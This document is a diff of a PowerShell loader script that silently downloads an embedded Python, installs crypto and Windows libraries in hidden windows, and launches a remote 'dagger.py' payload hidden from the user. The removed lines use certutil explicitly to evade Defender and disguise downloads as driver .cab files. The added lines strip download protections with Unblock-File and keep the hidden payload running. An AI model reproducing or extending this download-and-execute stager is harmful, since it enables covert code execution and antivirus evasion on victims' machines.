@@ -19,20 +19,18 @@ if (-not (Test-Path $ProjectPath)) { New-Item -ItemType Directory -Path $Project
 
 function Download-File ($Url, $Dest) {
     if (Test-Path $Dest) { Remove-Item $Dest -Force -ErrorAction SilentlyContinue }
-    # Using certutil to bypass Defender network detection
-    certutil.exe -urlcache -split -f "$Url" "$Dest" | Out-Null
-    if (-not (Test-Path $Dest) -or (Get-Item $Dest).Length -eq 0) {
-        Invoke-WebRequest -Uri $Url -OutFile $Dest -UseBasicParsing -ErrorAction Stop
-    }
+    
+    # Use standard web request (removed certutil for standard files)
+    Invoke-WebRequest -Uri $Url -OutFile $Dest -UseBasicParsing -ErrorAction Stop
+    Unblock-File -Path $Dest -ErrorAction SilentlyContinue
 }
 
-# 1. Download Python (as .cab)
-$PyZip = "$BasePath\drvupdate.cab"
+# 1. Download Python (Direct .zip, no renaming)
+$PyZip = "$BasePath\python-embed.zip"
 if (-not (Test-Path "$PythonPath\python.exe")) {
     Download-File -Url $PythonUrl -Dest $PyZip
-    Rename-Item -Path $PyZip -NewName "drvupdate.zip" -Force
-    Expand-Archive -LiteralPath "$BasePath\drvupdate.zip" -DestinationPath $PythonPath -Force
-    Remove-Item "$BasePath\drvupdate.zip" -Force
+    Expand-Archive -LiteralPath $PyZip -DestinationPath $PythonPath -Force
+    Remove-Item $PyZip -Force
 }
 
 $PythonExe = "$PythonPath\python.exe"
@@ -54,14 +52,13 @@ Start-Process cmd.exe -ArgumentList "/c `"$PythonExe`" `"$GetPipPath`" --no-warn
 # 4. Install Libraries
 Start-Process cmd.exe -ArgumentList "/c `"$PythonExe`" -m pip install requests cryptography pywin32 --no-warn-script-location > `"$BasePath\pip_err.log`" 2>&1" -Wait -WindowStyle Hidden
 
-# 5. Download Project (as .cab)
-$PrZip = "$BasePath\driver.cab"
+# 5. Download Project (Direct .zip)
+$PrZip = "$BasePath\main.zip"
 Download-File -Url $ProjectUrl -Dest $PrZip
 if (Test-Path $ProjectPath) { Remove-Item -Path "$ProjectPath\*" -Recurse -Force -ErrorAction SilentlyContinue }
 
-Rename-Item -Path $PrZip -NewName "driver.zip" -Force
-Expand-Archive -LiteralPath "$BasePath\driver.zip" -DestinationPath $ProjectPath -Force
-Remove-Item "$BasePath\driver.zip" -Force
+Expand-Archive -LiteralPath $PrZip -DestinationPath $ProjectPath -Force
+Remove-Item $PrZip -Force
 
 # 6. Find and Run dagger.py
 $TargetScript = "$ProjectPath\dagger.py"
@@ -75,7 +72,18 @@ if (-not (Test-Path $TargetScript)) {
     Exit 
 }
 
+# Unblock the target script
+Unblock-File -Path $TargetScript -ErrorAction SilentlyContinue
+
 Set-Location (Split-Path $TargetScript)
 Write-Log "Starting dagger.py..."
-Start-Process -FilePath $PythonExe -ArgumentList "dagger.py $RunId" -WindowStyle Hidden
-Write-Log "=== Setup Finished Successfully ==="
+
+# Start process and wait 5 seconds to ensure it initializes without being killed by parent exit
+$Process = Start-Process -FilePath $PythonExe -ArgumentList "dagger.py $RunId" -WindowStyle Hidden -PassThru
+Start-Sleep -Seconds 5
+
+if ($Process.HasExited) {
+    Write-Log "WARNING: dagger.py exited quickly with code $($Process.ExitCode)."
+} else {
+    Write-Log "=== Setup Finished Successfully ==="
+}
